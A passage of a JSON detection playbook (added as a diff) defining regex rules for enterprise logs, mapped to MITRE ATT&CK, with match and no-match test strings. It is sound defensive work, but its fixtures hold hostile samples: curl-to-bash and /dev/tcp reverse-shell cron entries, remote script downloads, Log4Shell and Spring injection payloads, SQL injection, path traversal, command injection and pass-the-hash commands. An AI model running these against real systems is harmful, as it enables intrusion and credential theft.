@@ -1,0 +1,3848 @@
+{
+  "schema": "1.0",
+  "name": "Enterprise Detection Playbook",
+  "description": "Organisation-grade detections mapped to MITRE ATT&CK techniques across all 14 Enterprise tactics and the Lockheed Martin Cyber Kill Chain. Always active.",
+  "platform": "Enterprise",
+  "log_type": "enterprise",
+  "total_rules": 128,
+  "rules": [
+    {
+      "id": "ENT-PER-006",
+      "name": "Cron persistence with network or shell payload",
+      "description": "Cron entry that downloads or launches a remote/shell payload.",
+      "severity": "High",
+      "category": "Persistence",
+      "pattern": "(?:crontab[^\\n]{0,60}|/etc/cron\\.d/\\S*|/var/spool/cron/\\S*)[^\\n]{0,240}(?:curl|wget|\\bnc\\s|bash\\s+-i|/dev/tcp|base64\\s+-d|python[23]?\\s+-c)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1053.003"
+      ],
+      "tags": [
+        "persistence",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "crontab: (root) REPLACE (root) */5 * * * * curl -s http://203.0.113.4/x.sh | bash",
+          "auditd: write /etc/cron.d/sysupdate content=\"* * * * * root /dev/tcp/203.0.113.4/4444\""
+        ],
+        "no_match": [
+          "crontab: (root) LIST (root)"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-001",
+      "name": "PsExec-style remote service execution",
+      "description": "Remote execution through the admin share / service control manager.",
+      "severity": "High",
+      "category": "Lateral Movement",
+      "pattern": "(?:\\bPSEXESVC(?:\\.exe)?\\b|\\\\\\\\\\S+\\\\ADMIN\\$\\\\\\S*\\.exe|EventID:7045\\b[^\\n]{0,200}(?:PSEXESVC|%COMSPEC%\\s+/c|\\\\\\\\127\\.0\\.0\\.1\\\\ADMIN\\$)|\\bpsexec(?:64)?(?:\\.exe)?\\s+\\\\\\\\)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1021.002",
+        "T1569.002"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:7045 ServiceName:PSEXESVC ImagePath:%SystemRoot%\\PSEXESVC.exe",
+          "CommandLine:psexec.exe \\\\srv02 -s cmd"
+        ],
+        "no_match": [
+          "EventID:7045 ServiceName:Adobe Update ImagePath:C:\\Program Files\\Adobe\\u.exe"
+        ]
+      }
+    },
+    {
+      "id": "ENT-LAT-003",
+      "name": "Pass-the-hash / NTLM network logon with explicit credentials",
+      "description": "Authentication using a password hash instead of a password.",
+      "severity": "High",
+      "category": "Lateral Movement",
+      "pattern": "(?:EventID:4624\\b[^\\n]{0,200}LogonType:\\s*(?:3|9)\\b[^\\n]{0,200}(?:AuthenticationPackageName:\\s*NTLM|LogonProcessName:\\s*seclogo)[^\\n]{0,200}(?:KeyLength:\\s*0\\b)|sekurlsa::pth|Invoke-TheHash|wmiexec\\.py\\s+[^\\n]{0,60}-hashes|pth-winexe)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1550.002"
+      ],
+      "tags": [
+        "lateral-movement",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4624 LogonType:9 LogonProcessName:seclogo AuthenticationPackageName:Negotiate KeyLength:0 AuthenticationPackageName:NTLM",
+          "CommandLine:wmiexec.py -hashes :31d6cfe0d16ae931b73c59d7e0c089c0 corp/admin@10.0.0.5",
+          "mimikatz # sekurlsa::pth /user:admin /domain:corp /ntlm:xyz"
+        ],
+        "no_match": [
+          "EventID:4624 LogonType:3 AuthenticationPackageName:Kerberos"
+        ]
+      }
+    },
+    {
+      "id": "ENT-COL-006",
+      "name": "Database dump command",
+      "description": "Bulk database export to a temporary location.",
+      "severity": "Medium",
+      "category": "Collection",
+      "pattern": "(?:mysqldump\\s+[^\\n]{0,80}--all-databases|pg_dump(?:all)?\\s+[^\\n]{0,80}-(?:F|f)\\s*\\S*(?:/tmp|/var/tmp|\\\\temp)|mongodump\\s+[^\\n]{0,60}--out\\s+\\S*(?:/tmp|/var/tmp)|sqlcmd\\s+[^\\n]{0,80}BACKUP\\s+DATABASE[^\\n]{0,60}(?:\\\\temp|\\\\public)|bcp\\s+\\S+\\s+out\\s+\\S+)",
+      "event_types": [
+        "linux_syslog",
+        "auditd",
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1213",
+        "T1005"
+      ],
+      "tags": [
+        "collection",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: mysqldump -u root -p --all-databases > /tmp/all.sql",
+          "bash: pg_dumpall -f /tmp/full.sql"
+        ],
+        "no_match": [
+          "bash: mysql -e \"select 1\""
+        ]
+      }
+    },
+    {
+      "id": "ENT-C2-004",
+      "name": "Tor / anonymizer network use",
+      "description": "Traffic to Tor or SOCKS chaining tools.",
+      "severity": "Medium",
+      "category": "Command and Control",
+      "pattern": "(?:\\.onion\\b|\\btor\\s+(?:exit|relay|circuit)\\b|\\b(?:torproject\\.org|torbrowser)\\b|SOCKS5?\\s+[^\\n]{0,30}:9(?:050|150)\\b|\\bproxychains4?\\b)",
+      "event_types": [
+        "dns",
+        "proxy",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1090.003"
+      ],
+      "tags": [
+        "command-and-control",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "dns: query: abcdefg234hijk.onion IN A",
+          "proxy: CONNECT www.torproject.org:443 from 10.0.0.9",
+          "bash: proxychains4 nmap -sT 10.0.0.0/24"
+        ],
+        "no_match": [
+          "proxy: CONNECT www.example.com:443 from 10.0.0.9"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-001",
+      "name": "Vulnerability scanner user-agent",
+      "description": "Request from a known vulnerability-scanning tool (user-agent).",
+      "severity": "Medium",
+      "category": "Reconnaissance",
+      "pattern": "(?:nmap scripting engine|nikto/|sqlmap/|masscan/|zgrab|nuclei|acunetix|openvas|wpscan|dirbuster|gobuster|feroxbuster|ffuf/|wfuzz)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1595.002"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.7 - - [10/Oct/2025:13:55:36 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (compatible; Nmap Scripting Engine)\"",
+          "198.51.100.4 - - [10/Oct/2025:13:55:36 +0000] \"GET /login HTTP/1.1\" 200 90 \"-\" \"sqlmap/1.7.2#stable\""
+        ],
+        "no_match": [
+          "203.0.113.7 - - [10/Oct/2025:13:55:36 +0000] \"GET / HTTP/1.1\" 200 512 \"-\" \"Mozilla/5.0 (Windows NT 10.0) Chrome/120\""
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-002",
+      "name": "Probe for sensitive files and backups",
+      "description": "Web request for repository, secret or backup files that should never be public.",
+      "severity": "Medium",
+      "category": "Reconnaissance",
+      "pattern": "\"(?:GET|HEAD)\\s+/(?:\\.git/(?:config|HEAD)|\\.env\\b|\\.aws/credentials|\\.svn/entries|\\.DS_Store|phpinfo\\.php|server-status|wp-config\\.php(?:\\.bak|~|\\.old)|backup\\.(?:zip|sql|tar\\.gz)|id_rsa\\b)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1595.003"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:01 +0000] \"GET /.git/config HTTP/1.1\" 404 153",
+          "198.51.100.9 - - [10/Oct/2025:10:00:02 +0000] \"GET /.env HTTP/1.1\" 404 153"
+        ],
+        "no_match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:01 +0000] \"GET /index.html HTTP/1.1\" 200 153"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-003",
+      "name": "Port scan detected by network sensor",
+      "description": "Network sensor reports scanning of ports/hosts.",
+      "severity": "Medium",
+      "category": "Reconnaissance",
+      "pattern": "(?:port\\s?scan(?:ning)?\\b[^\\n]{0,60}(?:detected|from|attempt)|\\bpsh_scan\\b|\\btcp_scan\\b|stealth scan|xmas scan|null scan|fin scan|portsweep)",
+      "event_types": [
+        "firewall",
+        "ids"
+      ],
+      "mitre": [
+        "T1595.001"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "Oct 10 10:00:00 fw01 snort: [Classification: Attempted Information Leak] Port Scan detected from 203.0.113.9",
+          "kernel: IN=eth0 SRC=203.0.113.9 PSH_SCAN"
+        ],
+        "no_match": [
+          "Oct 10 10:00:00 fw01 sshd: Accepted publickey for admin from 10.0.0.5"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-004",
+      "name": "DNS zone transfer attempt",
+      "description": "External host attempted a full DNS zone transfer (network reconnaissance).",
+      "severity": "Medium",
+      "category": "Reconnaissance",
+      "pattern": "(?:\\b(?:AXFR|IXFR)\\b[^\\n]{0,60}(?:query|request|transfer|denied|refused)|zone transfer\\s+(?:request|attempt|denied|refused))",
+      "event_types": [
+        "dns"
+      ],
+      "mitre": [
+        "T1590"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "named[812]: client 203.0.113.50#51422: zone transfer 'corp.example/AXFR/IN' denied",
+          "dns: AXFR request from 198.51.100.77 for corp.example refused"
+        ],
+        "no_match": [
+          "named[812]: client 10.0.0.5#4412: query: www.corp.example IN A +"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-005",
+      "name": "Mail user enumeration (VRFY/EXPN)",
+      "description": "Probing mail/web endpoints to enumerate valid accounts.",
+      "severity": "Low",
+      "category": "Reconnaissance",
+      "pattern": "\\b(?:VRFY|EXPN)\\s+[\\w.\\-]+(?:@[\\w.\\-]+)?|(?:user|username|account) enumeration",
+      "event_types": [
+        "mail",
+        "web_access"
+      ],
+      "mitre": [
+        "T1589"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "postfix/smtpd[2201]: 250 2.0.0 VRFY admin@corp.example from unknown[203.0.113.7]",
+          "WAF: username enumeration attempt on /wp-json/wp/v2/users"
+        ],
+        "no_match": [
+          "postfix/smtpd[2201]: connect from mail.partner.example[198.51.100.2]"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-006",
+      "name": "Adversary-in-the-middle phishing framework",
+      "description": "Indicators of a phishing / session-stealing proxy framework.",
+      "severity": "High",
+      "category": "Reconnaissance",
+      "pattern": "\\b(?:evilginx2?|modlishka|muraena|credential[- ]harvest(?:er|ing)?|phishing[- ]kit)\\b",
+      "event_types": [
+        "proxy",
+        "mail"
+      ],
+      "mitre": [
+        "T1598"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "proxy: blocked request to host matching evilginx phishlet login.microsoftonline.example",
+          "secure-email-gateway: credential harvesting page detected in message 8812"
+        ],
+        "no_match": [
+          "proxy: allowed request to login.microsoftonline.com"
+        ]
+      }
+    },
+    {
+      "id": "ENT-REC-007",
+      "name": "Internet-wide scanner service",
+      "description": "Request from an internet-wide scanning service (asset discovery by third parties).",
+      "severity": "Low",
+      "category": "Reconnaissance",
+      "pattern": "(?:censys|shodan(?:\\.io)?|internet-measurement|zmap/|binaryedge|leakix|netcraft)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1595"
+      ],
+      "tags": [
+        "reconnaissance",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.80 - - [10/Oct/2025:09:00:00 +0000] \"GET / HTTP/1.1\" 200 100 \"-\" \"Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)\""
+        ],
+        "no_match": [
+          "203.0.113.80 - - [10/Oct/2025:09:00:00 +0000] \"GET / HTTP/1.1\" 200 100 \"-\" \"curl/8.0.1\""
+        ]
+      }
+    },
+    {
+      "id": "ENT-RES-001",
+      "name": "Tool download from code-hosting or paste site",
+      "description": "Attacker-staged tooling pulled from a public code/paste host.",
+      "severity": "High",
+      "category": "Resource Development",
+      "pattern": "(?:curl|wget|invoke-webrequest|iwr|certutil|bitsadmin|downloadstring)[^\\n]{0,160}(?:raw\\.githubusercontent\\.com|gist\\.githubusercontent\\.com|pastebin\\.com/raw|paste\\.ee/r/|hastebin\\.com/raw|ngrok(?:-free)?\\.(?:io|app|dev))",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1608.002",
+        "T1105"
+      ],
+      "tags": [
+        "resource-development",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell -c \"iwr https://raw.githubusercontent.com/evil/tools/main/a.ps1 -OutFile C:\\Users\\Public\\a.ps1\"",
+          "wget https://pastebin.com/raw/aB3dE9 -O /tmp/x.sh"
+        ],
+        "no_match": [
+          "CommandLine:git clone https://github.com/corp/repo.git"
+        ]
+      }
+    },
+    {
+      "id": "ENT-RES-002",
+      "name": "Dynamic-DNS or tunnel-service domain contacted",
+      "description": "Host resolved/contacted a dynamic-DNS or free tunnelling domain, often attacker infrastructure.",
+      "severity": "Medium",
+      "category": "Resource Development",
+      "pattern": "\\b[\\w\\-]+\\.(?:duckdns\\.org|no-ip\\.(?:com|org|biz)|ddns\\.net|hopto\\.org|zapto\\.org|serveo\\.net|trycloudflare\\.com|pagekite\\.me|ngrok-free\\.app)\\b",
+      "event_types": [
+        "dns",
+        "proxy"
+      ],
+      "mitre": [
+        "T1583.001"
+      ],
+      "tags": [
+        "resource-development",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "dns: query: update-svc.duckdns.org IN A from 10.1.4.22",
+          "proxy: CONNECT lab1.trycloudflare.com:443 from 10.1.4.30"
+        ],
+        "no_match": [
+          "dns: query: www.example.com IN A from 10.1.4.22"
+        ]
+      }
+    },
+    {
+      "id": "ENT-RES-003",
+      "name": "Offensive framework artifact on host",
+      "description": "File or process named after a known offensive security framework.",
+      "severity": "High",
+      "category": "Resource Development",
+      "pattern": "\\b(?:cobalt ?strike|beacon\\.(?:exe|dll)|sliver-(?:client|server)|mythic_agent|brute ?ratel|msfvenom|meterpreter|covenant grunt|empire[- ]agent|havoc[- ]?c2)\\b",
+      "event_types": [
+        "windows_event",
+        "sysmon",
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1588.002"
+      ],
+      "tags": [
+        "resource-development",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:11 TargetFilename:C:\\Users\\Public\\beacon.dll",
+          "auditd: file created /opt/sliver-server"
+        ],
+        "no_match": [
+          "EventID:11 TargetFilename:C:\\Users\\Public\\report.docx"
+        ]
+      }
+    },
+    {
+      "id": "ENT-RES-004",
+      "name": "Ad-hoc payload staging web server",
+      "description": "Throw-away web server started, typically to stage payloads for transfer.",
+      "severity": "Medium",
+      "category": "Resource Development",
+      "pattern": "(?:python3?\\s+-m\\s+(?:http\\.server|SimpleHTTPServer)|php\\s+-S\\s+0\\.0\\.0\\.0:\\d+|updog\\b|busybox\\s+httpd\\s+-f\\s+-p)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1608"
+      ],
+      "tags": [
+        "resource-development",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "audit: execve python3 -m http.server 8000",
+          "CommandLine:php -S 0.0.0.0:8080 -t /tmp/out"
+        ],
+        "no_match": [
+          "audit: execve python3 manage.py runserver"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-001",
+      "name": "Log4Shell JNDI exploitation attempt",
+      "description": "JNDI lookup injection characteristic of CVE-2021-44228 (Log4Shell).",
+      "severity": "Critical",
+      "category": "Initial Access",
+      "pattern": "\\$\\{(?:\\$\\{[^{}]{1,30}\\}|[jJ])(?:\\$\\{[^{}]{1,30}\\}|[nN])(?:\\$\\{[^{}]{1,30}\\}|[dD])(?:\\$\\{[^{}]{1,30}\\}|[iI]):",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.5 - - [10/Oct/2025:10:00:00 +0000] \"GET /?x=${jndi:ldap://203.0.113.5:1389/a} HTTP/1.1\" 200 12",
+          "UA: ${${lower:j}ndi:${lower:l}dap://198.51.100.1/x}"
+        ],
+        "no_match": [
+          "203.0.113.5 - - [10/Oct/2025:10:00:00 +0000] \"GET /?q=${user} HTTP/1.1\" 200 12"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-002",
+      "name": "Spring / Java expression-injection exploit",
+      "description": "Expression-language injection used by Spring4Shell and related Java RCEs.",
+      "severity": "Critical",
+      "category": "Initial Access",
+      "pattern": "(?:class\\.module\\.classLoader|spring\\.cloud\\.function\\.routing-expression|T\\(java\\.lang\\.Runtime\\)\\.getRuntime|ognl:|%\\{\\(#_memberAccess)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "POST /app HTTP/1.1 class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di",
+          "header: spring.cloud.function.routing-expression: T(java.lang.Runtime).getRuntime().exec(\"id\")"
+        ],
+        "no_match": [
+          "POST /app HTTP/1.1 name=alice&role=user"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-003",
+      "name": "SQL injection payload in request",
+      "description": "Classic SQL-injection constructs in a web request.",
+      "severity": "High",
+      "category": "Initial Access",
+      "pattern": "(?:union(?:\\s|\\+|%20)+(?:all(?:\\s|\\+|%20)+)?select\\b|information_schema\\.(?:tables|columns)|\\bsleep\\(\\d+\\)|benchmark\\(\\d{5,},|waitfor(?:\\s|\\+|%20)+delay(?:\\s|\\+|%20)+['\"]|['\"]?(?:\\s|\\+|%20)+or(?:\\s|\\+|%20)+['\"]?1['\"]?=['\"]?1|;(?:\\s|\\+|%20)*drop(?:\\s|\\+|%20)+table|xp_cmdshell)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /item.php?id=1 UNION SELECT username,password FROM users-- HTTP/1.1\" 200 512",
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /item.php?id=1%27%20or%201=1-- HTTP/1.1\" 200 512",
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /search?q=a;WAITFOR+DELAY+'0:0:5' HTTP/1.1\" 200 5"
+        ],
+        "no_match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /item.php?id=17 HTTP/1.1\" 200 512"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-004",
+      "name": "Directory traversal / local file inclusion",
+      "description": "Path-traversal sequences reaching sensitive system files.",
+      "severity": "High",
+      "category": "Initial Access",
+      "pattern": "(?:(?:\\.\\./|\\.\\.\\\\){2,}(?:etc/(?:passwd|shadow)|windows/win\\.ini|boot\\.ini|proc/self/environ)|(?:%2e%2e%2f|%2e%2e/|\\.\\.%2f){2,}|(?:\\.\\.%5c){2,}|/etc/(?:passwd|shadow)(?:\\s|\"|%00))",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /view?f=../../../../etc/passwd HTTP/1.1\" 200 1500",
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /view?f=%2e%2e%2f%2e%2e%2fwindows/win.ini HTTP/1.1\" 400 12"
+        ],
+        "no_match": [
+          "198.51.100.9 - - [10/Oct/2025:10:00:00 +0000] \"GET /docs/readme.txt HTTP/1.1\" 200 10"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-005",
+      "name": "OS command injection in web request",
+      "description": "Shell metacharacters followed by a command in a request line.",
+      "severity": "High",
+      "category": "Initial Access",
+      "pattern": "\"(?:GET|POST|PUT)\\s+\\S*(?:;|%3b|\\|\\||%7c%7c|`|%60|\\$\\(|%24%28)(?:\\s|\\+|%20)*(?:cat|id|whoami|uname|wget|curl|nc|bash|sh|ping)(?:\\s|\\+|%20|\\b)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /ping?host=8.8.8.8;cat%20/etc/hostname HTTP/1.1\" 200 22",
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /x?c=a|| whoami HTTP/1.1\" 200 2"
+        ],
+        "no_match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /ping?host=8.8.8.8 HTTP/1.1\" 200 22"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-006",
+      "name": "Exchange ProxyShell / ProxyLogon exploitation",
+      "description": "Request pattern of Exchange ProxyShell/ProxyLogon exploitation.",
+      "severity": "Critical",
+      "category": "Initial Access",
+      "pattern": "(?:/autodiscover/autodiscover\\.json\\?@\\S*(?:/mapi/nspi|/powershell|/ecp)|/ecp/DDI/DDIService\\.svc/SetObject|X-AnonResource-Backend|X-BEResource=\\S+/~\\d)",
+      "event_types": [
+        "http",
+        "web_access",
+        "iis"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"POST /autodiscover/autodiscover.json?@evil.example/mapi/nspi/?&Email=autodiscover/autodiscover.json%3F@evil.example HTTP/1.1\" 200 0"
+        ],
+        "no_match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"POST /autodiscover/autodiscover.xml HTTP/1.1\" 200 800"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-007",
+      "name": "Edge-device / CMS known exploit path",
+      "description": "Known exploit URL of VPN/firewall/CMS products (Citrix, Fortinet, Confluence, Laravel, F5).",
+      "severity": "Critical",
+      "category": "Initial Access",
+      "pattern": "(?:/vpn/\\.\\./vpns/|/remote/fgt_lang\\?lang=/\\.\\./|/pages/doenterpagevariables\\.action|/template/aui/text-inline\\.vm|/_ignition/execute-solution|/cgi-bin/(?:\\.%2e/){2,}|/mgmt/tm/util/bash|/api/v2/cmdb/system/admin;/\\.\\./)",
+      "event_types": [
+        "http",
+        "web_access"
+      ],
+      "mitre": [
+        "T1190"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /vpn/../vpns/cfg/smb.conf HTTP/1.1\" 200 400",
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession HTTP/1.1\" 200 4"
+        ],
+        "no_match": [
+          "203.0.113.7 - - [10/Oct/2025:10:00:00 +0000] \"GET /vpn/index.html HTTP/1.1\" 200 400"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-008",
+      "name": "Default or guest account logon",
+      "description": "Successful logon with a built-in account that should be disabled or never used interactively.",
+      "severity": "High",
+      "category": "Initial Access",
+      "pattern": "EventID:4624\\b[^\\n]{0,300}TargetUserName:\\s*(?:guest|defaultaccount|krbtgt)\\b",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1078.001"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:4624 LogonType:3 TargetUserName:Guest IpAddress:10.4.4.4"
+        ],
+        "no_match": [
+          "EventID:4624 LogonType:3 TargetUserName:alice IpAddress:10.4.4.4"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-009",
+      "name": "VPN / remote-access authentication failure",
+      "description": "Failed login against an internet-facing remote-access service.",
+      "severity": "Medium",
+      "category": "Initial Access",
+      "pattern": "(?:ssl-?vpn|globalprotect|anyconnect|pulse ?secure|vpn)[^\\n]{0,100}(?:login|logon|auth(?:entication)?)[^\\n]{0,30}(?:fail(?:ed|ure)?|denied|rejected)",
+      "event_types": [
+        "firewall",
+        "vpn"
+      ],
+      "mitre": [
+        "T1133"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "fortigate: sslvpn login fail user=\"jsmith\" srcip=203.0.113.50 reason=\"sslvpn_login_permission_denied\"",
+          "GlobalProtect: authentication failed for user bob from 198.51.100.2"
+        ],
+        "no_match": [
+          "fortigate: sslvpn login success user=\"jsmith\" srcip=203.0.113.50"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-010",
+      "name": "Phishing message detected by mail security",
+      "description": "Mail security flagged a phishing or malicious-link/attachment message.",
+      "severity": "Medium",
+      "category": "Initial Access",
+      "pattern": "(?:phish(?:ing)?|malicious\\s+(?:url|link|attachment)|spear-?phish)[^\\n]{0,80}(?:detected|blocked|quarantined|delivered|reported)",
+      "event_types": [
+        "mail",
+        "o365"
+      ],
+      "mitre": [
+        "T1566"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "mailgw: phishing email detected and quarantined from billing@pay-secure.example to cfo@corp.example",
+          "O365: malicious attachment delivered to user hr@corp.example"
+        ],
+        "no_match": [
+          "mailgw: clean message delivered to hr@corp.example"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-011",
+      "name": "Removable-media autorun execution",
+      "description": "Autorun-style execution from removable media.",
+      "severity": "Medium",
+      "category": "Initial Access",
+      "pattern": "(?:autorun\\.inf|usb[^\\n]{0,40}(?:autorun|auto-?run)[^\\n]{0,40}(?:execut|launch|run))",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1091"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "EventID:11 TargetFilename:E:\\autorun.inf",
+          "kernel: usb-storage autorun executed setup.exe from /media/usb0"
+        ],
+        "no_match": [
+          "EventID:11 TargetFilename:E:\\photos\\img1.jpg"
+        ]
+      }
+    },
+    {
+      "id": "ENT-IA-012",
+      "name": "Package install from untrusted registry",
+      "description": "Dependency install redirected to an unofficial package index (dependency-confusion / typosquat risk).",
+      "severity": "Medium",
+      "category": "Initial Access",
+      "pattern": "(?:npm|yarn|pnpm)\\s+(?:install|i|add)[^\\n]{0,80}--registry[= ]https?://(?!registry\\.npmjs\\.org|registry\\.yarnpkg\\.com)|pip3?\\s+install[^\\n]{0,80}--(?:extra-)?index-url[= ]https?://(?!pypi\\.org)",
+      "event_types": [
+        "linux_syslog",
+        "auditd"
+      ],
+      "mitre": [
+        "T1195"
+      ],
+      "tags": [
+        "initial-access",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "bash: npm install left-pad --registry https://evil-mirror.example/npm",
+          "bash: pip install requests --extra-index-url http://203.0.113.9/simple"
+        ],
+        "no_match": [
+          "bash: npm install left-pad --registry https://registry.npmjs.org/"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-001",
+      "name": "Encoded PowerShell command",
+      "description": "PowerShell launched with a Base64-encoded command, a common way to hide payloads.",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "powershell(?:\\.exe)?[^\\n]{0,120}\\s-(?:e|ec|enc|encodedcommand)\\s+[A-Za-z0-9+/=]{24,}",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
+      "mitre": [
+        "T1059.001",
+        "T1027"
+      ],
+      "tags": [
+        "execution",
+        "enterprise"
+      ],
+      "enabled": true,
+      "tests": {
+        "match": [
+          "CommandLine:powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+        ],
+        "no_match": [
+          "CommandLine:powershell.exe -File C:\\scripts\\backup.ps1"
+        ]
+      }
+    },
+    {
+      "id": "ENT-EXE-002",
+      "name": "PowerShell download cradle",
+      "description": "PowerShell downloads and executes remote code in memory.",
+      "severity": "High",
+      "category": "Execution",
+      "pattern": "(?:(?:iex|invoke-expression)[^\\n]{0,80}(?:new-object\\s+net\\.webclient|downloadstring|invoke-webrequest|\\biwr\\b)|downloadstring\\(\\s*['\"]https?://|(?:iwr|invoke-webrequest)[^\\n]{0,120}\\|\\s*iex)",
+      "event_types": [
+        "windows_event",
+        "sysmon"
+      ],
